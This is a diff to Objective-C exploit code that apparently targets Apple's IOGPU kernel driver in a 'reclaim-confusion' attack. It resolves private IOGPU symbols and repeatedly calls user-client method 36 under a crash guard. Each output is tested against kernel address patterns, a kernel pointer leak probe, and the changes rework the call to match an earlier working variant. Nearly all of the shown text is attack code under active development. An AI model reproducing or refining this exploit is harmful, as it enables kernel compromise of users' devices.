@@ -36,7 +36,7 @@
 #import <string.h>
 #import <unistd.h>
 
-#define P192_BUILD @"p192-reclaim-confusion-v4-bytesnocopy"
+#define P192_BUILD @"p192-reclaim-confusion-v5-readerfix"
 
 typedef mach_port_t io_service_t;
 extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *, mach_vm_size_t, int);
@@ -162,7 +162,7 @@ static void p192_guards(void) {
     if (!buf) { L(@"STOP: bytesNoCopy create failed"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
     void *ref = ((void *(*)(id, SEL))objc_msgSend)(buf, NSSelectorFromString(@"resourceRef"));
     if (!ref) { L(@"STOP: no resourceRef"); if (lfd>=0){fcntl(lfd,F_FULLFSYNC);close(lfd);} return log; }
-    int (*getTy)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceGetType");
+    int (*getTy)(void *) = (int (*)(void *))dlsym(iogpu, "IOGPUResourceGetResourceType");
     uint64_t (*getU64)(void *) = (uint64_t (*)(void *))dlsym(iogpu, "IOGPUResourceGetGPUVirtualAddressLength");
     int ty = getTy ? getTy(ref) : -1;
     uint32_t rid = *(uint32_t *)((uint8_t *)ref + 0x30);
@@ -208,18 +208,19 @@ static void p192_guards(void) {
     uint32_t shaped = 0, refused = 0, ok36 = 0, total = 0;
     uint64_t shapedVals[8]; memset(shapedVals, 0, sizeof shapedVals);
     for (int t = 0; t < 400; t++) {
-        uint64_t in[3]; in[0] = rid; in[1] = (t % 16) * 0x100; in[2] = 0x40;
-        uint64_t o1 = 0; size_t o1s = 8;
+        uint64_t in[3]; in[0] = rid; in[1] = 0; in[2] = 0x1000;   /* p122 law */
+        uint64_t o1 = 0; uint32_t o1c = 1;
         kern_return_t kr = 0;
         if (sigsetjmp(p192_jmp, 1) == 0) {
             p192_in = 1;
-            kr = callScalar(rconn, 36, in, 3, &o1, &o1s, NULL, NULL, NULL, NULL);
+            /* p122's exact shape: IOConnectCallMethod(conn,36,in,3,NULL,0,&out,&outCnt,NULL,NULL) */
+            kr = callScalar(rconn, 36, in, 3, NULL, 0, &o1, &o1c, NULL, NULL);
             p192_in = 0;
         } else { p192_in = 0; kr = -1; }
         total++;
         if (kr == 0) {
             ok36++;
-            if ((o1 >> 32) == 0xfffffe00 || (o1 >> 40) == 0xffffff) {
+            if ((o1 >> 32) == 0xfffffe00 || (o1 >> 36) == 0xfffffff) {
                 shaped++;
                 if (shaped <= 8) shapedVals[shaped-1] = o1;
             }
